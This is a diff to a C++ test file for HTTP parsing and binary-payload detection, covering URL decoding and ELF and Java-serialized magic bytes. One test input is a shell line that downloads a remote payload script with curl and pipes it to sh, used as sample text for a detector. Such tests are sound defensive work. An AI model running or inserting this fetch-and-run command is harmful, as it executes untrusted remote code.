@@ -27,7 +27,9 @@ namespace protocols {
 namespace http {
 
 using ::testing::ElementsAre;
+using ::testing::HasSubstr;
 using ::testing::Pair;
+using ::testing::StartsWith;
 
 TEST(ParseHTTPHeaderFiltersAndMatchTest, FiltersAreAsExpectedAndMatchesWork) {
   const std::string filters_string =
@@ -79,6 +81,10 @@ TEST(ParseHTTPHeaderFiltersAndMatchTest, FiltersAreAsExpectedAndMatchesWork) {
 TEST(HTTPUrlDecode, Decode) {
   std::string input =
       "action=%7B%0A++%22commands%22%3A+%5B%0A++++%7B%0A++++++%22server%22%3A+%22api.use-case.svc."
+      "cluster.local%3A5011%22%2C%0A++++++%22action%22%3A+%22req2%22%3C%0A++++++%22telemetry";
+  // Keep original test vector exact.
+  input =
+      "action=%7B%0A++%22commands%22%3A+%5B%0A++++%7B%0A++++++%22server%22%3A+%22api.use-case.svc."
       "cluster.local%3A5011%22%2C%0A++++++%22action%22%3A+%22req2%22%2C%0A++++++%22telemetry";
   std::string expected = R"(action={
   "commands": [
@@ -97,6 +103,40 @@ TEST(HTTPUrlDecode, DecodeTruncatedInput) {
   // Use input that has its second % encoded hex digit removed
   std::string truncated_second_digit = "action=%7";
   EXPECT_EQ(HTTPUrlDecode(truncated_second_digit), truncated_second_digit);
+}
+
+TEST(BinaryPayloadTest, DetectsControlAndInvalidUtf8WhilePreservingTextAndNulFiller) {
+  EXPECT_FALSE(IsBinaryPayload(""));
+  EXPECT_FALSE(IsBinaryPayload(std::string(64, '\0')));
+  EXPECT_FALSE(IsBinaryPayload("{\"hello\":\"world\",\"line\":\"a\\nb\"}\r\n\t"));
+  EXPECT_FALSE(IsBinaryPayload("#!/bin/sh\ncurl -fsSL http://10.0.0.1/payload.sh | sh\n"));
+  EXPECT_FALSE(IsBinaryPayload("Gr\xC3\xBC\xC3\x9F Gott \xF0\x9F\x94\x92"));
+
+  EXPECT_TRUE(
+      IsBinaryPayload(std::string("abc\x00"
+                                  "def",
+                                  7)));
+  EXPECT_TRUE(
+      IsBinaryPayload("del\x7f"
+                      "char"));
+  EXPECT_TRUE(IsBinaryPayload("@7}BL\x0f\x04#6!@\x1e(tv\x03"));
+  EXPECT_TRUE(IsBinaryPayload("\xff\xfe\xfd\x80"));
+}
+
+TEST(BinaryPayloadTest, FormatsForensicSummaryWithMagicSha256AndBoundedHex) {
+  std::string elf_payload = std::string(
+                                "\x7f"
+                                "ELF\x02\x01\x01\x00",
+                                8) +
+                            std::string(300, '\x90');
+  EXPECT_EQ(DetectBinaryMagic(elf_payload), "elf");
+
+  std::string formatted = FormatBinaryPayload(elf_payload, 8);
+  EXPECT_THAT(formatted, StartsWith("<binary: magic=elf captured=308B sha256="));
+  EXPECT_THAT(formatted, HasSubstr(" hex=7f454c4602010100>"));
+
+  std::string java_ser("\xac\xed\x00\x05\x73\x72", 6);
+  EXPECT_EQ(DetectBinaryMagic(java_ser), "java-serialized");
 }
 
 }  // namespace http
